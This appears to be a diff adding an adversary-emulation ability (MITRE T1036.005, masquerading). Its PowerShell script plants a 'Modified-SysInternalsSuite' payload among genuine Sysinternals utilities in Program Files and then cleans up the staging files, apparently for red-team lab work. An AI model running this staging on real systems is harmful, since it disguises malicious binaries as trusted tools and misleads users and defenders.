@@ -1,0 +1,62 @@
+- tactic: stage-capabilities
+  technique_name: 'Masquerading: Match Legitimate Name or Location'
+  technique_id: T1036.005
+  name: Planting Modified Sysinternals Utilities Lab
+  description: Uploading payloads masquerading as via modified SysInternalsSuite
+  executors:
+  - name: psh
+    platform: windows
+    command: "Expand-Archive -Path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite.zip\"\
+      \ -DestinationPath \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\"\
+      \ -Force;\n\nif (! $?) {\n  write-host \"Error moving files to #{profile_user}\\\
+      Downloads\";\n  exit 1;\n}\n\nMove-Item Modified-SysInternalsSuite.zip \"C:\\\
+      Users\\#{profile_user}\\Downloads\" -Force;\nExpand-Archive -LiteralPath \"\
+      C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" -DestinationPath\
+      \ \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\" -Force;\n\
+      \nif (! $?) {\n  write-host \"Error expanding files to #{profile_user}\\Downloads\"\
+      ;\n  exit 1;\n}\n\n$dir_exists=Test-Path -path \"C:\\Program Files\\SysInternalsSuite\"\
+      ;\nif ($dir_exists -eq $true) {\n  write-host \"[*] SysInternalsSuite folder\
+      \ exists within \\\"C:\\Program Files\\\", copying over payloads then removing\
+      \ folder from Downloads.\";\n  Move-Item -path \"C:\\Users\\#{profile_user}\\\
+      Downloads\\SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\
+      \\\" -Force;\n  Move-Item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\
+      \\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n} else\
+      \ {\n  mkdir \"C:\\Program Files\\SysInternalsSuite\";\n  Copy-Item -Path \"\
+      C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\\\\*\" -Destination\
+      \ \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n  Copy-Item -Path \"\
+      C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\\*\" -Destination\
+      \ \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n}\n\nif (test-path -path\
+      \ \"SysInternalsSuite.zip\") {\n  Remove-Item -path \"filesystem::SysInternalsSuite.zip\"\
+      \ -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\\
+      Modified-SysInternalsSuite.zip\" ) {\n  remove-item -path \"C:\\Users\\#{profile_user}\\\
+      Downloads\\Modified-SysInternalsSuite.zip\" -force;\n}\n\nif (test-path -path\
+      \ \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\") {\n\
+      \  remove-item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\"\
+      \ -recurse -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\\
+      Downloads\\SysInternalsSuite\") {\n  Remove-Item -path  \"C:\\Users\\#{profile_user}\\\
+      Downloads\\SysInternalsSuite\" -recurse -force;\n}\n\nSet-Location -path \"\
+      C:\\Program Files\\SysInternalsSuite\";\nif ($?) {\n  gci;\n  write-host \"\
+      [*] Successfully planted files\"\n} else {\n  write-host \"[!] Error downloading\
+      \ and planting modified system tools.\"\n}"
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - Modified-SysInternalsSuite.zip
+    uploads: []
+    timeout: 120
+    parsers: []
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - build-capabilities
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: true
+  id: 0dde133f-d358-432f-8684-0942c778703b
